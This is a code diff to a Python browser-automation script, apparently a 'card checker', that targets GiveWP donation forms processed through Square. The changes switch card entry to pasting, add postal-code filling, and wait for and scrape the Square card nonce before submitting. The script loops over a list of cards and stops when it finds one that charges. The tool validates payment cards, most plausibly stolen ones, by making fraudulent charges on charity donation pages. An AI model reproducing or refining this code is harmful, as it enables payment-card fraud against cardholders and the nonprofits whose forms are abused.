@@ -1,6 +1,6 @@
 #!/usr/bin/env python3
 # ============================================================
-#  main.py — GiveWP + Square Checker (multi-card, no nonce wait)
+#  main.py — GiveWP + Square Checker (multi-card, paste, postal)
 # ============================================================
 
 import asyncio
@@ -116,7 +116,6 @@ class GiveWPSquareChecker:
                     except Exception:
                         pass
 
-                # intercept donate POST to force One Time
                 async def intercept_donate(route):
                     request = route.request
                     if "givewp-route=donate" in request.url and request.method == "POST":
@@ -185,7 +184,7 @@ class GiveWPSquareChecker:
 
                 self._log(f"GiveWP iframe: {give_frame.url[:100]}")
 
-                # STEP 0: amount + Donate now
+                # STEP 0: amount
                 self._log("=== STEP 0: amount ===")
 
                 for sel in ['input#amount-custom', 'input[placeholder*="amount" i]']:
@@ -365,6 +364,7 @@ class GiveWPSquareChecker:
 
                 self._log(f"card iframe found")
 
+                # fill card using paste (insert_text)
                 async def try_fill(selectors, value, label):
                     for sel in selectors:
                         try:
@@ -372,11 +372,13 @@ class GiveWPSquareChecker:
                             if await loc.count() > 0:
                                 await loc.click()
                                 await card_frame.wait_for_timeout(200)
-                                await loc.type(value, delay=100)
+                                await loc.fill("")
+                                await card_frame.wait_for_timeout(100)
+                                await page.keyboard.insert_text(value)
                                 await card_frame.wait_for_timeout(300)
                                 await loc.blur()
                                 await card_frame.wait_for_timeout(500)
-                                self._log(f"{label} filled")
+                                self._log(f"{label} filled (paste)")
                                 return True
                         except Exception:
                             continue
@@ -386,8 +388,75 @@ class GiveWPSquareChecker:
                 await try_fill(['#expirationDate', 'input[name="expirationDate"]'], exp_str, "expiry")
                 await try_fill(['#cvv', 'input[name="cvv"]'], cvv, "cvv")
 
-                # استنى 3 ثواني بس للـ nonce (مش 60)
-                await give_frame.wait_for_timeout(3000)
+                # wait for postal code to appear (after CVV)
+                await card_frame.wait_for_timeout(1000)
+
+                postal_filled = False
+                postal_selectors = [
+                    '#postalCode',
+                    'input[name="postalCode"]',
+                    'input[name="postal_code"]',
+                    'input[autocomplete="postal-code"]',
+                    'input[placeholder*="postal" i]',
+                    'input[placeholder*="zip" i]',
+                    'input[id*="postal" i]',
+                    'input[id*="zip" i]',
+                ]
+                for sel in postal_selectors:
+                    try:
+                        loc = card_frame.locator(sel).first
+                        if await loc.count() > 0:
+                            if await loc.is_visible():
+                                await loc.click()
+                                await card_frame.wait_for_timeout(200)
+                                await page.keyboard.insert_text(zip_code)
+                                await card_frame.wait_for_timeout(300)
+                                await loc.blur()
+                                self._log(f"postal filled = {zip_code}")
+                                postal_filled = True
+                                break
+                    except Exception:
+                        continue
+
+                if not postal_filled:
+                    self._log("postal code not found (may not be required)")
+
+                await card_frame.wait_for_timeout(1000)
+
+                # wait for nonce (max 15s)
+                self._log("waiting for nonce...")
+                nonce_found = False
+                for i in range(15):
+                    await give_frame.wait_for_timeout(1000)
+                    if captured["nonce"]:
+                        self._log(f"nonce captured: {captured['nonce'][:40]}...")
+                        nonce_found = True
+                        break
+                    try:
+                        val = await give_frame.evaluate("""
+                            () => {
+                                const inputs = document.querySelectorAll('input');
+                                for (const inp of inputs) {
+                                    if (inp.name && inp.name.includes('square-card-nonce') && inp.value) {
+                                        return inp.value;
+                                    }
+                                }
+                                return null;
+                            }
+                        """)
+                        if val:
+                            captured["nonce"] = val
+                            self._log(f"nonce in form: {val[:40]}...")
+                            nonce_found = True
+                            break
+                    except Exception:
+                        pass
+
+                if not nonce_found:
+                    self._log("no nonce after 15s")
+                    # continue anyway — maybe form submits without nonce in hidden input
+
+                await give_frame.wait_for_timeout(1000)
 
                 # FINAL SUBMIT
                 self._log("=== FINAL SUBMIT ===")
@@ -413,7 +482,7 @@ class GiveWPSquareChecker:
                     return {"ok": False, "status": "ERROR",
                             "message": "submit button not found"}
 
-                # wait for response
+                # wait for response (max 60s)
                 for i in range(60):
                     await page.wait_for_timeout(1000)
                     if response_data["checkout_response"]:
@@ -499,7 +568,6 @@ class GiveWPSquareChecker:
 def main():
     url = (sys.argv[1] if len(sys.argv) > 1 else "").strip() or os.environ.get("TARGET_URL", "").strip() or DEFAULT_URL
     
-    # لو فيه كارت في argv، استخدمه. لو لأ، استخدم القائمة
     if len(sys.argv) > 2:
         cards = [sys.argv[2].strip()]
     else:
@@ -531,7 +599,7 @@ def main():
             print("✅ CHARGE FOUND! Stopping.")
             break
 
-    # final summary
+    # summary
     print(f"\n\n{'='*60}")
     print("SUMMARY")
     print(f"{'='*60}")
